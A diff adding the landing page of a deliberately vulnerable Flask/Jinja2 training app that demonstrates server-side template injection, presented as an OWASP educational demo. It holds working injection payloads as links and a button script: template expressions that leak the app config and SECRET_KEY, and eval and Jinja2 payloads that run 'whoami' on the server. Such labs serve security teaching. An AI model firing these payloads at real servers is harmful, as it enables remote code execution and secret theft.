@@ -1,0 +1,206 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>OWASP Top 10 - SSTI Vulnerability Demo</title>
+    <meta charset="UTF-8">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            padding: 20px;
+        }
+        
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            background: white;
+            border-radius: 10px;
+            box-shadow: 0 10px 40px rgba(0,0,0,0.2);
+            overflow: hidden;
+        }
+        
+        .header {
+            background: #2c3e50;
+            color: white;
+            padding: 30px;
+            text-align: center;
+        }
+        
+        .header h1 {
+            font-size: 2.5em;
+            margin-bottom: 10px;
+        }
+        
+        .header p {
+            opacity: 0.9;
+        }
+        
+        .warning {
+            background: #e74c3c;
+            color: white;
+            padding: 15px;
+            text-align: center;
+            font-weight: bold;
+        }
+        
+        .content {
+            padding: 30px;
+        }
+        
+        .card {
+            background: #f8f9fa;
+            border-left: 4px solid #e74c3c;
+            padding: 20px;
+            margin-bottom: 20px;
+            border-radius: 5px;
+            transition: transform 0.2s;
+        }
+        
+        .card:hover {
+            transform: translateX(5px);
+        }
+        
+        .card h3 {
+            color: #e74c3c;
+            margin-bottom: 10px;
+        }
+        
+        .card a {
+            display: inline-block;
+            margin-top: 10px;
+            color: #3498db;
+            text-decoration: none;
+            font-weight: bold;
+        }
+        
+        .card a:hover {
+            text-decoration: underline;
+        }
+        
+        .code {
+            background: #2c3e50;
+            color: #e83e8c;
+            padding: 10px;
+            border-radius: 5px;
+            font-family: 'Courier New', monospace;
+            font-size: 0.9em;
+            overflow-x: auto;
+            margin: 10px 0;
+        }
+        
+        .footer {
+            background: #ecf0f1;
+            padding: 20px;
+            text-align: center;
+            color: #7f8c8d;
+        }
+        
+        button {
+            background: #3498db;
+            color: white;
+            border: none;
+            padding: 10px 20px;
+            border-radius: 5px;
+            cursor: pointer;
+            margin-top: 10px;
+        }
+        
+        button:hover {
+            background: #2980b9;
+        }
+        
+        .danger-btn {
+            background: #e74c3c;
+        }
+        
+        .danger-btn:hover {
+            background: #c0392b;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <h1>🔓 OWASP Top 10 - SSTI Demo</h1>
+            <p>Server-Side Template Injection Vulnerability</p>
+        </div>
+        
+        <div class="warning">
+            ⚠️ WARNING: This application contains CRITICAL vulnerabilities! ⚠️<br>
+            For educational purposes only. Do not deploy in production!
+        </div>
+        
+        <div class="content">
+            <h2>What is SSTI?</h2>
+            <p>Server-Side Template Injection (SSTI) occurs when user input is embedded into a template in an unsafe manner, allowing attackers to inject template directives and execute arbitrary code on the server.</p>
+            
+            <br>
+            
+            <div class="card">
+                <h3>📝 Basic SSTI (render_template_string)</h3>
+                <p>Direct injection into template string. Most dangerous!</p>
+                <div class="code">GET /ssti1?name={{ config }}</div>
+                <a href="/ssti1?name={{ config }}" target="_blank">Try it →</a>
+            </div>
+            
+            <div class="card">
+                <h3>📁 Dynamic Template Name</h3>
+                <p>User controls which template file is loaded.</p>
+                <div class="code">GET /ssti2?template=index.html</div>
+                <a href="/ssti2?template=index.html" target="_blank">Try it →</a>
+            </div>
+            
+            <div class="card">
+                <h3>🔢 Expression Evaluator (eval)</h3>
+                <p>User input passed to eval() - leads to RCE.</p>
+                <div class="code">GET /ssti3?expr=__import__('os').system('whoami')</div>
+                <a href="/ssti3?expr=2+2" target="_blank">Try it →</a>
+            </div>
+            
+            <div class="card">
+                <h3>🔍 Search with SSTI</h3>
+                <p>Search functionality with template injection.</p>
+                <div class="code">GET /ssti4?q={{ config.SECRET_KEY }}</div>
+                <a href="/ssti4?q={{ config.SECRET_KEY }}" target="_blank">Try it →</a>
+            </div>
+            
+            <div class="card">
+                <h3>✅ Safe Version (for comparison)</h3>
+                <p>Properly escaped template - no SSTI vulnerability.</p>
+                <div class="code">GET /safe?name={{ config }}</div>
+                <a href="/safe?name={{ config }}" target="_blank">Try it →</a>
+            </div>
+            
+            <div class="card">
+                <h3>🎯 Exploit Examples</h3>
+                <p>Ready-to-use payloads for SSTI exploitation.</p>
+                <a href="/exploits">View Exploits →</a>
+            </div>
+        </div>
+        
+        <div class="footer">
+            <p>Created for educational purposes | OWASP Top 10:2025 SSTI Demo</p>
+            <button class="danger-btn" onclick="testRCE()">
+                🚀 Test RCE (click at your own risk!)
+            </button>
+            <p style="font-size: 12px; margin-top: 10px;">⚠️ This will execute 'whoami' command on the server</p>
+        </div>
+    </div>
+    
+    <script>
+        function testRCE() {
+            // Безопасный способ открыть URL с RCE-пейлоадом
+            // Индекс 400 может отличаться, используем более надежный пейлоад
+            const payload = encodeURIComponent("{{ request.application.__globals__.__builtins__.__import__('os').popen('whoami').read() }}");
+            window.open('/ssti1?name=' + payload);
+        }
+    </script>
+</body>
+</html>
